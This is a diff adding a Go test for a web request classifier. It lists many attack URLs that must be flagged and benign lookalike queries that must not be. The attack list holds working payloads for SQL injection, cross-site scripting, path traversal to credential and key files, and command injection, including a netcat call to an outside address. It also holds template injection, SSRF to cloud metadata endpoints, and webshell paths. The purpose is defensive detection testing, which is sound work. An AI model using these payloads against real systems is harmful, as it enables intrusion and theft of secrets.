@@ -1,0 +1,182 @@
+package parse
+
+import (
+	"strings"
+	"testing"
+)
+
+// More ways to write the usual attacks, and more of what ordinary visitors
+// send that looks a little like them.
+func TestMoreForms(t *testing.T) {
+	for _, u := range strings.Fields(moreAttacks) {
+		if classify("GET", u, plainUA).Threat&Attack == 0 {
+			t.Errorf("missed %s", u)
+		}
+	}
+	for _, u := range strings.Fields(moreOrdinary) {
+		if r := classify("GET", u, plainUA); r.Threat&Attack != 0 {
+			t.Errorf("%s: %b", u, r.Threat)
+		}
+	}
+}
+
+const moreAttacks = `
+/p?id=1'%20AND%20'1'='1
+/p?id=1%20RLIKE%20SLEEP(5)
+/p?id=1;SELECT%20PG_SLEEP(5)
+/p?u=admin'--%20-
+/p?u=admin'%23
+/p?id=1%20AND%20(SELECT%201%20FROM(SELECT%20COUNT(*),CONCAT(version(),FLOOR(RAND(0)*2))x%20FROM%20t%20GROUP%20BY%20x)a)
+/p?id=1'%20AND%20ASCII(SUBSTR((SELECT%20password%20FROM%20users%20LIMIT%201),1,1))>64--
+/p?id=if(now()=sysdate(),sleep(15),0)
+/p?id='%20or%20true--
+/p?id=-1'%20UNION/*!50000SELECT*/%201,2,3--%20-
+/p?id=1%20or%20not%20false
+/p?id=1'||(select%20'x'%20from%20dual)||'
+/p?id=(select(0)from(select(sleep(3)))v)
+/p?id=1%20AND%201=CONVERT(int,@@version)
+/p?id=1'%09oR%0A2%3E1--
+/p?sort=(CASE%20WHEN%20(1=1)%20THEN%20name%20ELSE%20id%20END)
+/p?id=1%20and%20exists(select%20*%20from%20users)
+/p?id=1%20%26%26%201=1
+/p?id=1'%20AND%201%20LIKE%201--
+/p?id=1/**/UNION/**/SELECT/**/NULL
+/s?q=<img/src/onerror=alert(1)>
+/s?q=<svg/onload=alert(1)>
+/s?q=%22%20autofocus%20onfocus=alert(1)%20x=%22
+/s?q=<details%20open%20ontoggle=confirm(1)>
+/s?q=<a%20href=javas%26%2399;ript:alert(1)>x</a>
+/s?q=';alert(document.domain)//
+/s?q=<x%20onclick=top['al'%2b'ert'](1)>x
+/s?q=%22-prompt(1)-%22
+/s?q=<iframe%20srcdoc='%26lt;script>'>
+/s?q=%2BADw-script%2BAD4-alert(1)
+/d?f=....//....//etc/passwd
+/d?f=/etc/issue
+/d?f=/proc/1/environ
+/d?f=/proc/version
+/d?f=/var/log/apache2/access.log
+/d?f=/var/www/html/config.php
+/d?f=C:/inetpub/wwwroot/web.config
+/d?f=/root/.ssh/id_rsa
+/d?f=/home/www/.bash_history
+/static/..%5c..%5cwindows/win.ini
+/x.aspx::$DATA
+/d?f=/etc/nginx/nginx.conf
+/d?f=/etc/ssh/sshd_config
+/d?f=/etc/crontab
+/app//..;/..;/manager/status
+/c?h=1%0aid
+/c?h=1%0a/usr/bin/id
+/c?h=1;/usr/bin/id
+/c?h=1|nc%201.2.3.4%2099
+/c?h=$(sleep%205)
+/c?h=1;w\ho\ami
+/c?h=1;who''ami
+/c?h=;c$@at%20/etc/pas?wd
+/c?h=1%26%26type%20C:%5cfile
+/c?h=1;cat$IFS$9/etc/passwd
+/t?n={{7*7}}
+/t?n=%23set($x=7*7)$x
+/t?n={{request.application}}
+/t?n=<%25=%20system('id')%20%25>
+/t?n=${T(java.lang.Runtime).getRuntime().exec('id')}
+/t?n=@(1%2b1)
+/t?n=<!--%23exec%20cmd=%22id%22-->
+/t?n=assert(1)
+/t?n=O:8:%22stdClass%22:0:{}
+/f?url=http://127.1/
+/f?url=http://0/
+/f?url=http://[::1]/
+/f?url=http://localtest.me/
+/f?url=http://169.254.169.254/
+/f?url=http://metadata/computeMetadata/v1/
+/f?url=http%3A%2F%2F10.0.0.5%3A8080%2F
+/f?url=http://127.0.0.1.nip.io/
+/f?url=http://2130706433/
+/l?user=*)(uid=*))(|(uid=*
+/x?q=x'%20or%20count(//user)=1
+/graphql?query={__schema{types{name}}}
+/a?x=1%0d%0aSet-Cookie:%20a=b
+/_layouts/15/ToolPane.aspx?DisplayMode=Edit&a=/ToolPane.aspx
+/_layouts/16/spinstall0.aspx
+/app/rest/users/id:1/tokens/RPC2
+/hax?jsp=/app/rest/server;.jsp
+/OA_HTML/configurator/UiServlet
+/OA_HTML/SyncServlet
+/api/v1/validate/code
+/geoserver/wfs?request=GetPropertyValue&valueReferences=exec(java.lang.Runtime.getRuntime(),'id')
+/cgi-bin/.%2e/.%2e/bin/sh
+/storage/filesvr.dn?t=x
+/mifs/rs/api/v2/featureusage?format=x
+/mifs/aad/api/v2/authorized/users
+/api/v2.0/cmdb/system/admin%3f/../../../../../cgi-bin/fwbcgi
+/vpn/../vpns/cfg/smb.conf
+/index.php?s=/Index/\think\app/invokefunction&function=call_user_func_array
+/wp-admin/admin-ajax.php?action=duplicator_download&file=../wp-config.php
+/solr/admin/cores?action=STATUS
+/.well-known/security.txt/../../.env
+/up.php?cmd=whoami
+/uploads/a.php
+/wp-content/uploads/2026/01/x.php
+/x.aspx?cmd=dir
+/tmp.php?0=system&1=id
+/a.jsp?pwd=023&i=id
+/wp-content/plugins/hellopress/wp_filemanager.php
+/.well-known/acme-challenge/index.php
+/wp-includes/fonts/about.php
+`
+
+const moreOrdinary = `
+/search?q=select+a+plan+from+our+list
+/search?q=union+jobs+or+trade+groups
+/search?q=O'Brien+and+sons
+/search?q=rock+%26+roll
+/search?q=drop+table+legs
+/search?q=C%23+and+.net;+entry+level
+/search?q=price+<+100+or+price+>+50
+/search?q=1+or+2+bedrooms
+/blog/etc/passwd-managers
+/shop?sort=price&order=asc
+/redirect?url=https://partner.example/page
+/docs/id;jsessionid=ABC123
+/img?src=https://cdn.example/a.png
+/s?q=don't+--+stop
+/s?q=what's+on;+today
+/calc?expr=2*(3%2B4)
+/s?q=cat+food;+dog+food
+/u?name=%E5%BC%A0%E4%BC%9F
+/feed?tags=a|b|c
+/contact?msg=Hello,%0D%0Als+is+my+name%0D%0Aid+like+a+quote
+/contact?msg=Dear+team%0AHost+the+party%0ASleep+well%0Acat+and+dog
+/contact?msg=Steps:%0A-+find+a+bag%0A-+sort+it
+/go?next=/home/index
+/go?next=/account/etc/overview
+/files?path=/home/reports/2026
+/files?path=/var/data/report.pdf
+/s?q=true+or+false+quiz
+/s?q=is+1+and+true+same
+/s?q=%22black+and+white%22+photo
+/s?q=%22rock%22+and+%22roll%22
+/s?q=cats+%26%26+dogs
+/s?q=tom+%26+jerry
+/fields?f=name|id|price
+/s?q=convert(cm,+inch)
+/docs?file=C:%5Cdata%5Creport.pdf
+/s?q=nginx.conf+example
+/s?q=where+is+web.config
+/s?q=C:%5CUsers+folder
+/calendar?title=On+call+=+me
+/s?q=%3Cb+class=x%3Eon+sale=now%3C/b%3E
+/api?data=%7B%22a%22:%22it's+%5C%22ok%5C%22%22%7D
+/s?q=%22%22+empty+%7C+quoted
+/redirect?url=https://zero.example/0/
+/meta?u=https://metadata.example.com/x
+/s?q=5+%26%26+6
+/s?code=ABC-123&key=blue
+/s?q=Smith+%26+Sons;+cat+%26+dog+hotel
+/report?range=2026-01-01%0A2026-02-01
+/s?q=php+7+%7C+8
+/s?q=O'Neil+and+sons+true+story
+/s?q=men's+or+true+size
+`
